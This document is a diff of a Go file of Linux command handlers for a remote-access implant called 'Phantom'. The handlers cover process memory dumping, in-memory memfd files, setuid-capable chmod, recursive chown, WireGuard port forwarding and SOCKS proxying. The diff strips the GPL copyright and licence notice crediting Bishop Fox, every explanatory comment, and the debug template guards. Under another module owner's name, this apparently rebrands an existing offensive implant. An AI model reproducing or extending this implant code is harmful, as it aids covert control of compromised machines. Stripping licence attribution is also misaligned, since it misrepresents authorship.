@@ -1,22 +1,5 @@
 package handlers
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"fmt"
@@ -38,9 +21,7 @@ import (
 	"github.com/cryptdefender3232/phantom/protobuf/phantompb"
 	"google.golang.org/protobuf/proto"
 
-	// {{if .Config.Debug}}
 	"log"
-	// {{end}}
 )
 
 var (
@@ -76,22 +57,17 @@ var (
 		phantompb.MsgMountReq:       mountHandler,
 		phantompb.MsgGrepReq:        grepHandler,
 
-		// Wasm Extensions - Note that execution can be done via a tunnel handler
 		phantompb.MsgRegisterWasmExtensionReq:   registerWasmExtensionHandler,
 		phantompb.MsgDeregisterWasmExtensionReq: deregisterWasmExtensionHandler,
 		phantompb.MsgListWasmExtensionsReq:      listWasmExtensionsHandler,
 
-		// {{if .Config.IncludeWG}}
-		// Wireguard specific
 		phantompb.MsgWGStartPortFwdReq:   wgStartPortfwdHandler,
 		phantompb.MsgWGStopPortFwdReq:    wgStopPortfwdHandler,
 		phantompb.MsgWGListForwardersReq: wgListTCPForwardersHandler,
 		phantompb.MsgWGStartSocksReq:     wgStartSocksHandler,
 		phantompb.MsgWGStopSocksReq:      wgStopSocksHandler,
 		phantompb.MsgWGListSocksReq:      wgListSocksServersHandler,
-		// {{end}}
 
-		// Linux Only
 		phantompb.MsgChmodReq:   chmodHandler,
 		phantompb.MsgChownReq:   chownHandler,
 		phantompb.MsgChtimesReq: chtimesHandler,
@@ -102,7 +78,6 @@ var (
 	}
 )
 
-// GetSystemHandlers - Returns a map of the linux system handlers
 func GetSystemHandlers() map[uint32]RPCHandler {
 	return linuxHandlers
 }
@@ -111,9 +86,7 @@ func dumpHandler(data []byte, resp RPCResponse) {
 	procDumpReq := &phantompb.ProcessDumpReq{}
 	err := proto.Unmarshal(data, procDumpReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 	res, err := procdump.DumpProcess(procDumpReq.Pid)
@@ -153,9 +126,7 @@ func taskHandler(data []byte, resp RPCResponse) {
 	task := &phantompb.TaskReq{}
 	err = proto.Unmarshal(data, task)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -193,7 +164,6 @@ func memfilesListHandler(_ []byte, resp RPCResponse) {
 	path := fmt.Sprintf("/proc/%d/fd/", pid)
 	dir, rootDirEntry, files, err := getDirList(path)
 
-	// Convert directory listing to protobuf
 	timezone, offset := time.Now().Zone()
 	dirList := &phantompb.Ls{Path: dir, Timezone: timezone, TimezoneOffset: int32(offset)}
 	if err == nil {
@@ -204,9 +174,8 @@ func memfilesListHandler(_ []byte, resp RPCResponse) {
 	dirList.Files = []*phantompb.FileInfo{}
 	rootDirInfo, err := rootDirEntry.Info()
 	if err == nil {
-		// We should not get an error because we created the DirEntry object from the FileInfo object
 		dirList.Files = append(dirList.Files, &phantompb.FileInfo{
-			Name:    ".", // Cannot use the name from the FileInfo / DirEntry because that is the name of the directory
+			Name:    ".",
 			Size:    rootDirInfo.Size(),
 			ModTime: rootDirInfo.ModTime().Unix(),
 			Mode:    rootDirInfo.Mode().String(),
@@ -217,7 +186,6 @@ func memfilesListHandler(_ []byte, resp RPCResponse) {
 	}
 
 	for _, dirEntry := range files {
-		//log.Printf("File: %s\n", dirEntry.Name())
 		dirEntry.Name()
 
 		fileInfo, err := dirEntry.Info()
@@ -227,7 +195,6 @@ func memfilesListHandler(_ []byte, resp RPCResponse) {
 			phantomFileInfo.Size = fileInfo.Size()
 			phantomFileInfo.ModTime = fileInfo.ModTime().Unix()
 			phantomFileInfo.Mode = fileInfo.Mode().String()
-			// Check if this is a symlink, and if so, add the path the link points to
 			if fileInfo.Mode()&os.ModeSymlink == os.ModeSymlink {
 
 				link_str, err := os.Readlink(path + dirEntry.Name())
@@ -245,7 +212,6 @@ func memfilesListHandler(_ []byte, resp RPCResponse) {
 		}
 	}
 
-	// Send back the response
 	data, err := proto.Marshal(dirList)
 	resp(data, err)
 }
@@ -259,9 +225,7 @@ func memfilesAddHandler(_ []byte, resp RPCResponse) {
 	memfdName := taskrunner.RandomString(8)
 	memfd, err := syscall.BytePtrFromString(memfdName)
 	if err != nil {
-		//{{if .Config.Debug}}
 		log.Printf("Error during conversion: %s\n", err)
-		//{{end}}
 		return
 	}
 	if runtime.GOARCH == "386" {
@@ -286,9 +250,7 @@ func memfilesRmHandler(data []byte, resp RPCResponse) {
 	memfilesRmReq := &phantompb.MemfilesRmReq{}
 	err := proto.Unmarshal(data, memfilesRmReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -325,21 +287,17 @@ func chmodHandler(data []byte, resp RPCResponse) {
 	chmodReq := &phantompb.ChmodReq{}
 	err := proto.Unmarshal(data, chmodReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
 	chmod := &phantompb.Chmod{}
 	target, _ := filepath.Abs(chmodReq.Path)
 	chmod.Path = target
-	// Make sure file exists
 	_, err = os.Stat(target)
 
 	chmod.Response = &commonpb.Response{}
 	if err == nil {
-		// Convert string to octal number
 		octal, err := strconv.ParseInt(chmodReq.FileMode, 8, 32)
 		if err == nil {
 
@@ -347,10 +305,8 @@ func chmodHandler(data []byte, resp RPCResponse) {
 			setgid := octal & 02000
 			setstcky := octal & 01000
 
-			// Cast the octal number to fs.FileMode
 			fileMode := os.FileMode(octal)
 
-			// Found this was necessary because the constructor above doesn't set special permissions
 			if setuid > 0 {
 				fileMode = fileMode | os.ModeSetuid
 			}
@@ -397,7 +353,6 @@ func chmodHandler(data []byte, resp RPCResponse) {
 
 func chownHandler(data []byte, resp RPCResponse) {
 
-	// variable definitions so goto won't break
 	var uid_str string
 	var gid_str string
 	var gid uint64
@@ -409,9 +364,7 @@ func chownHandler(data []byte, resp RPCResponse) {
 	chownReq := &phantompb.ChownReq{}
 	err = proto.Unmarshal(data, chownReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -452,7 +405,6 @@ func chownHandler(data []byte, resp RPCResponse) {
 		goto finished
 	}
 
-	// Check if the recursive flag is set and the path is a directory
 	if chownReq.Recursive {
 
 		err := filepath.WalkDir(target, func(file string, d fs.DirEntry, err error) error {
